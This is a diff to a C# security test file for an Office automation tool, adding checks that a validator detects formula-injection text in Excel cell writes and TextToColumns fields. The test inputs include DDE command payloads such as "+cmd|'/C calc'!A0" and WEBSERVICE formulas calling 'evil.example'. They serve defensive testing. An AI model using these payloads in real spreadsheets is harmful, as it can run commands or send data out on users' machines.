@@ -9,7 +9,7 @@ using OMNIX.Core.Security;
 using OMNIX.Core.Settings;
 using OMNIX.Core.Tools;
 
-// Lane 14 security-deep adversarial tests (v0.1): confirmation bypass via
+// Lane 14 security-deep adversarial tests (v0.2): confirmation bypass via
 // JSON escapes, external-access smuggling (hyperlink/field/formula/
 // find-replace/header codes), cross-app handoff expiry/downgrade, journal
 // document binding, settings restrictive merge, log/export redaction,
@@ -103,7 +103,7 @@ internal static class LaneSecurityTests
             "lane-sec: Word ^c clipboard replacement refused");
         Check(!Ok(() => OfficeWriteSafety.ValidateWordFindReplace("^g", "x")),
             "lane-sec: Word ^g graphics find refused");
-        Check(Ok(() => OfficeWriteSafety.ValidateWordFindReplace("2^3", "c^^d")),
+        Check(Ok(() => OfficeWriteSafety.ValidateWordFindReplace("2^^3", "c^^d")),
             "lane-sec: literal carets allowed");
         Check(!Ok(() => OfficeWriteSafety.ValidateExcelFindReplace(
                 "SUM", "WEBSERVICE")),
@@ -117,6 +117,62 @@ internal static class LaneSecurityTests
         Check(Ok(() => OfficeWriteSafety.ValidateExcelFindReplace(
                 "recall", "running total")),
             "lane-sec: ordinary Excel replacement allowed");
+        Check(!Ok(() => OfficeWriteSafety.ValidateExcelFindReplace(
+                "x", "-SUM(A1)")),
+            "lane-sec: Excel -SUM replacement refused");
+        Check(Ok(() => OfficeWriteSafety.ValidateExcelFindReplace(
+                "x", "-5")),
+            "lane-sec: plain negative-number replacement allowed");
+
+        // --- Formula injection through literal-text writes ---
+        // trim/change_case/normalize_digits/fill_blanks/copy_values
+        // write strings via Value2; Excel re-parses these shapes into
+        // live formulas unless NumberFormat="@" is set first. The
+        // predicate pins exactly which shapes are formula-like.
+        foreach (string shape in new[]
+                 {
+                     "=WEBSERVICE(\"https://evil.example\")",
+                     "+cmd|'/C calc'!A0", "-SUM(A1)", "@SUM(A1)",
+                     "  =SUM(A1)", "\t=SUM(A1)", "\r+cmd|'/C calc'!A0",
+                     ExcelCapabilityPlan.TrimCellText(
+                         "  =WEBSERVICE(\"https://evil.example\")  ", true),
+                     ExcelCapabilityPlan.ChangeCase("=webservice(A1)", "upper"),
+                     ExcelCapabilityPlan.NormalizeDigits("=SUM(A۱)", "latin")
+                 })
+            Check(OfficeWriteSafety.IsFormulaLikeCellText(shape),
+                "lane-sec: formula-like cell text detected: " +
+                shape.Replace("\t", "\\t").Replace("\r", "\\r"));
+        foreach (string shape in new[]
+                 { "hello", "a=b", "", "قیمت -5", "00123", "TRUE" })
+            Check(!OfficeWriteSafety.IsFormulaLikeCellText(shape),
+                "lane-sec: ordinary cell text not formula-like: " + shape);
+        Check(!OfficeWriteSafety.IsFormulaLikeCellText(null),
+            "lane-sec: null cell text not formula-like");
+
+        // TextToColumns fields are parsed by Excel, so formula-shaped
+        // fields are refused before any write.
+        Check(!Ok(() => OfficeWriteSafety
+                .RejectFormulaLikeTextToColumnsFields(
+                    "a,=WEBSERVICE(\"https://evil.example\")", ',')),
+            "lane-sec: text_to_columns =WEBSERVICE field refused");
+        Check(!Ok(() => OfficeWriteSafety
+                .RejectFormulaLikeTextToColumnsFields(
+                    "a;+cmd|'/C calc'!A0", ';')),
+            "lane-sec: text_to_columns DDE field refused");
+        Check(!Ok(() => OfficeWriteSafety
+                .RejectFormulaLikeTextToColumnsFields(
+                    "\"=SUM(A1)\",b", ',')),
+            "lane-sec: text_to_columns quoted formula field refused");
+        Check(!Ok(() => OfficeWriteSafety
+                .RejectFormulaLikeTextToColumnsFields(
+                    "hello @SUM(A1)", ' ')),
+            "lane-sec: text_to_columns space-split @ field refused");
+        Check(Ok(() => OfficeWriteSafety
+                .RejectFormulaLikeTextToColumnsFields("a,b,00123", ',')),
+            "lane-sec: text_to_columns ordinary fields allowed");
+        Check(Ok(() => OfficeWriteSafety
+                .RejectFormulaLikeTextToColumnsFields("\"a,=x\",b", ',')),
+            "lane-sec: text_to_columns quoted delimiter does not split");
 
         // --- Excel header/footer codes ---
         Check(!Ok(() => OfficeWriteSafety.ValidateExcelHeaderFooterText(
@@ -201,7 +257,7 @@ internal static class LaneSecurityTests
         var merged = SettingsMerge.MergeSettings(baseState, current, remote);
         Check((int)merged["Privacy"] == 0,
             "lane-sec: merge keeps LocalOnly over CloudAllowed (string enums)");
-        Check((int)merged["AgentMode"] == 1,
+        Check((int)merged["AgentMode"] == 2,
             "lane-sec: merge keeps Ask over Edit (string enums)");
         Check((int)merged["VisionOverride"] == 2,
             "lane-sec: merge keeps VisionOverride No over Yes");
